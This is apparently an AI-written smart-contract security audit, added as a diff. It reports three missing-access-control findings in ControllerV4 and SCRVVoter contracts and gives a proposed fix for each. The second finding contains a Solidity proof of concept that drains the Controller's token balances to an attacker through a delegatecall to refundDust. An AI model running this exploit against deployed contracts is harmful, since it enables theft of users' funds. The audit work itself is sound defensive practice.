@@ -1,0 +1,113 @@
+Based on my analysis of the smart contracts, I've identified the following access control issues:
+
+## 1. ControllerV4.earn() - Missing Access Control
+
+**Function:** `earn` (src/ControllerV4.sol, lines ~113-123)
+
+**Issue:** The `earn` function is `public` with no access control, allowing anyone to trigger token transfers from the Controller to strategies. While the PickleJar is the intended caller (via `IController(controller).earn(address(token), _bal)`), there's no verification that the caller is the authorized jar for that token. Compare this with the `withdraw` function which correctly checks `require(msg.sender == jars[_token], "!jar")`.
+
+An attacker could call `earn` to force the Controller to send any tokens it holds (e.g., dust from `swapExactJarForJar` operations) to the strategy, potentially manipulating deposit timing or strategy state.
+
+**Proof of Concept:**
+```solidity
+// Attacker can call earn directly without being the jar
+controller.earn(tokenAddress, amount); // No access check - anyone can call
+// This forces controller to transfer its token balance to the strategy
+```
+
+**Fix:** Add access control similar to `withdraw`:
+```solidity
+function earn(address _token, uint256 _amount) public {
+    require(msg.sender == jars[_token], "!jar");
+    // ... rest of function
+}
+```
+
+---
+
+## 2. ControllerV4.swapExactJarForJar() - Arbitrary Delegatecall with User-Controlled Data
+
+**Function:** `swapExactJarForJar` and `_execute` (src/ControllerV4.sol, lines ~191-267)
+
+**Issue:** The `_execute` function performs a `delegatecall` to approved jar converters with **user-provided data**. While targets are validated against `approvedJarConverters`, the calldata is entirely attacker-controlled. Since `delegatecall` executes in the Controller's context (`address(this)` = Controller), any function on the approved converter can be invoked with arbitrary arguments.
+
+For example, `UniswapV2ProxyLogic.refundDust()` can be called via delegatecall to transfer **all** of the Controller's token balances to an arbitrary recipient:
+
+```solidity
+function refundDust(IUniswapV2Pair pair, address recipient) public {
+    address token0 = pair.token0();
+    address token1 = pair.token1();
+    IERC20(token0).safeTransfer(recipient, IERC20(token0).balanceOf(address(this)));
+    IERC20(token1).safeTransfer(recipient, IERC20(token1).balanceOf(address(this)));
+}
+```
+
+When delegatecalled, `address(this)` resolves to the Controller, draining its balances.
+
+**Proof of Concept:**
+```solidity
+// Assume Controller holds DAI from dust/previous operations
+address wethDaiPair = 0xA478c2975Ab1Ea89e8196811F51A7B7Ade33eB11;
+address attacker = 0x...;
+
+// Attacker crafts swapExactJarForJar call
+address payable[] memory targets = new address payable[](1);
+targets[0] = payable(address(uniswapV2ProxyLogic)); // approved converter
+
+bytes[] memory data = new bytes[](1);
+// Call refundDust with WETH-DAI pair and attacker address
+data[0] = abi.encodeWithSignature(
+    "refundDust(address,address)",
+    wethDaiPair,
+    attacker
+);
+
+controller.swapExactJarForJar(
+    fromJar, toJar, smallAmount, 0, // _toJarMinAmount = 0 to avoid revert
+    targets, data
+);
+// Result: Controller's DAI and WETH balances transferred to attacker
+```
+
+**Fix:** Restrict which functions can be called via delegatecall, or validate the calldata against expected function selectors. Alternatively, use `call` instead of `delegatecall` and handle token transfers explicitly.
+
+---
+
+## 3. SCRVVoter.lock() and deposit() - Missing Access Control
+
+**Function:** `lock` and `deposit` (src/strategies/curve/scrv-voter.sol, lines ~47-49 and ~82-96)
+
+**Issue:** Both `lock()` and `deposit()` are `external` with no access control, allowing anyone to trigger CRV locking and gauge deposits. While `vote`, `withdraw`, `harvest`, and `claimRewards` are correctly restricted to `strategies[msg.sender]`, `lock` and `deposit` are not.
+
+```solidity
+function lock() external {
+    crvLocker.increaseAmount(IERC20(crv).balanceOf(address(crvLocker)));
+}
+
+function deposit(address _gauge, address _token) external {
+    uint256 _balance = IERC20(_token).balanceOf(address(this));
+    IERC20(_token).safeTransfer(address(crvLocker), _balance);
+    // ... deposits to gauge
+}
+```
+
+An attacker could call `lock()` to force CRV locking at unfavorable times, or call `deposit()` with arbitrary gauge/token parameters to misdirect funds.
+
+**Fix:** Add strategy access control:
+```solidity
+function lock() external {
+    require(strategies[msg.sender], "!strategy");
+    crvLocker.increaseAmount(IERC20(crv).balanceOf(address(crvLocker)));
+}
+
+function deposit(address _gauge, address _token) external {
+    require(strategies[msg.sender], "!strategy");
+    // ... rest
+}
+```
+
+---
+
+**Summary of Most Critical Issue:**
+
+Function `swapExactJarForJar` / `_execute` (lines ~191-267 in src/ControllerV4.sol) has the most severe access control issue. The delegatecall with user-controlled data to approved converters allows any external caller to invoke arbitrary converter functions in the Controller's context, enabling theft of the Controller's token balances through functions like `refundDust`. The target whitelist (`approvedJarConverters`) is insufficient because it doesn't restrict *which functions* are called or *with what arguments*.
